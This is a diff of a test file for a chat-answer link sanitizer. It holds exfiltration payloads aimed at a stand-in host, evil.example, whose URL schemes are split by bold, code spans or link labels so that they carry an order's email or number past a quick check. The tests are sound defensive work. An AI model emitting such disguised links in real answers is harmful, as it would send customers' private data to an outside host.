@@ -13,8 +13,8 @@ import { createElement } from 'react'
 import { renderToStaticMarkup } from 'react-dom/server'
 import { expect, test, vi } from 'vitest'
 import { cleanAnswerLinks } from '../../../server/egress/answer-links.ts'
-import { answerWith, CONTEXT_CASES, KANJI_CASES, KANJI_HOST, KANJI_PATH, kanjiLeaks, ORDER_TOKENS, orderLeaks, ROUND4_CASES, SPACE_CASES } from '../../../server/egress/testing/answer-link-cases.ts'
-import { scanAddresses } from '../../../shared/answer-links.ts'
+import { answerWith, CONTEXT_CASES, CUT_JOINTS, CUT_SCHEME_CASES, CUT_TARGETS, CUT_WRAPS, cutScheme, KANJI_CASES, KANJI_HOST, KANJI_PATH, kanjiLeaks, ORDER_TOKENS, orderLeaks, ROUND4_CASES, SPACE_CASES } from '../../../server/egress/testing/answer-link-cases.ts'
+import { mayHoldAddress, scanAddresses } from '../../../shared/answer-links.ts'
 import { extractArgCandidates } from '../../../shared/taint/index.ts'
 import { Markdown } from './markdown/renderer'
 
@@ -287,20 +287,7 @@ const ACROSS: [string, string][] = [
   ['a www. address in a label, then text', `[www.evil.example/?d=](x)${SECRET}`],
   ['a reference link\'s label, then text', `[${AT}][r]${E}\n\n[r]: /x`],
   ['a reference link\'s shown address, then text', `[x][r]${E}\n\n[r]: ${AT}`],
-  // Opus's review of db3a449f: the scheme itself cut by markup. The page draws `https://` and no part of the text as
-  // written holds it, so the quick check turned the whole text away before the parser read it.
-  ['a scheme cut by bold', `htt**p**s://evil.example/?d=${E}`],
-  ['a scheme cut by emphasis', `htt*p*s://evil.example/?d=${E}`],
-  ['a scheme cut by a strike', `htt~~p~~s://evil.example/?d=${E}`],
-  ['a scheme cut by a code span', `htt\`p\`s://evil.example/?d=${SECRET}`],
-  ['www. cut by bold', `ww**w**.evil.example/?d=${SECRET}`],
-  // The same cut by a link or an image, which no pass over the characters can read through: such a text is parsed.
-  ['a scheme cut by a link\'s label', `ht[tp](x)s:evil.example/${SECRET}`],
-  ['www. cut by a link\'s label', `[ww](x)w.evil.example/?d=${SECRET}`],
-  ['a scheme cut by an image\'s text', `ht![tp](x)s:evil.example/${SECRET}`],
-  ['a scheme that starts as an image\'s address', `![](htt)ps:evil.example/${SECRET}`],
-  ['www. that starts as an image\'s address', `![](ww)w.evil.example/?d=${SECRET}`],
-  ['a scheme cut by a reference link\'s label', `ht[tp]s:evil.example/${SECRET}\n\n[tp]: x`],
+  ...CUT_SCHEME_CASES,
 ]
 test.each(ACROSS.flatMap(([name, written]) => [[`${name}, host listed`, written, HOSTS], [`${name}, no host listed`, written, []]] as [string, string, string[]][]))(
   'across nodes, %s: no run of characters the chat draws is an address carrying the order\'s email or number', async (_, written, linkHosts) => {
@@ -313,8 +300,38 @@ test.each(ACROSS.flatMap(([name, written]) => [[`${name}, host listed`, written,
     expect(html).toContain('https://trailgear.example.test/bottles')
   })
 
+// The same with nothing beside it: no other address in the text, so nothing but the cut scheme gets it read at all.
+test.each(CUT_SCHEME_CASES.flatMap(([name, written]) => [[`${name}, host listed`, written, HOSTS], [`${name}, no host listed`, written, []]] as [string, string, string[]][]))(
+  'alone in the answer, %s: the chat draws no address carrying the order\'s email or number', async (_, written, linkHosts) => {
+    const { text, removed } = await cleanAnswerLinks(written, production)
+    expect(removed).toBeGreaterThan(0)
+    const html = renderToStaticMarkup(createElement(Markdown, { text, linkHosts, linksChecked: true }))
+    expect(refusedRuns(html)).toEqual([])
+    expect(leftovers4(html)).toEqual([])
+  })
+
+// The quick check against the renderer itself: a scheme or `www.` cut anywhere and wrapped in any inline markup. A
+// text the quick check turns away is stored as written, so the page must draw no `http:`, `https:` or `www.` from it;
+// and whatever the check leaves of any of them draws no address carrying the order's email or number.
+const cutSchemes = fc.tuple(fc.constantFrom(...CUT_TARGETS), fc.array(fc.integer({ min: 1, max: 7 }), { minLength: 1, maxLength: 3 }),
+  fc.array(fc.constantFrom(...CUT_WRAPS), { minLength: 4, maxLength: 4 }), fc.array(fc.constantFrom(...CUT_JOINTS), { minLength: 4, maxLength: 4 }), fc.constantFrom('', '', ...CUT_JOINTS, '\n\n[r]: x', '\n\n[^n]: note'))
+  .map(([target, cuts, wraps, joints, tail]) => cutScheme(target, cuts, wraps, joints, tail))
+fcTest.prop([cutSchemes, fc.boolean()], { numRuns: 3000 })(
+  'a cut scheme alone: a text the quick check turns away draws no scheme, and no text leaves a drawn address carrying the order\'s email or number', async (written, listed) => {
+    expect(scanAddresses(written).error).toBeUndefined()
+    const linkHosts = listed ? HOSTS : []
+    if (!mayHoldAddress(written)) {
+      const drawn = drawnRuns(renderToStaticMarkup(createElement(Markdown, { text: written, linkHosts, linksChecked: true })))
+      expect(drawn.filter(run => /https?:|www\./i.test(run.replace(/[\t\n\r]/g, '')))).toEqual([])
+    }
+    const clean = await cleanAnswerLinks(written, production)
+    const html = renderToStaticMarkup(createElement(Markdown, { text: clean.text, linkHosts, linksChecked: true }))
+    expect(refusedRuns(html)).toEqual([])
+    expect(leftovers4(html)).toEqual([])
+  })
+
 // The pieces that put an address and a token in two nodes next to each other, with the fragments above around them.
-const JOINTS = ['](x)', '](/x)', `](${AT})`, '](https://trailgear.example.test/a)', '**', '*', '`', '~~', '![](x)', '![', '[', '[^n]', '<b>', '</b>', '4815', '1623', '\n\n[^n]: ', '\n\n[r]: ', '][r]']
+const JOINTS = ['](x)', '](/x)', `](${AT})`, '](https://trailgear.example.test/a)', '**', '*', '`', '~~', '<', '>', '` ', ' `', '![](x)', '![', '[', '[^n]', '<b>', '</b>', '4815', '1623', '\n\n[^n]: ', '\n\n[r]: ', '][r]']
 // Parts of a scheme and of `www.`, so the joints cut the scheme itself (`htt**p**s://`, `ht[tp](x)s:`, `![](ww)w.`).
 const CUTS = ['h', 'ht', 'htt', 'tp', 'p', 'ps://evil.example/?d=', 's://evil.example/?d=', 's:evil.example/', '://evil.example/?d=', 'w', 'ww', 'w.evil.example/?d=', '.evil.example/?d=', '](htt)', '](ww)', '\n\n[tp]: x']
 const acrossFragments = fc.array(fc.oneof({ weight: 3, arbitrary: fc.constantFrom(AT, 'www.evil.example/?d=', E, SECRET, ...JOINTS) }, { weight: 2, arbitrary: fc.constantFrom(...CUTS) }, { weight: 1, arbitrary: fc.constantFrom(...PIECES4) }), { minLength: 2, maxLength: 12 }).map(a => a.join(''))
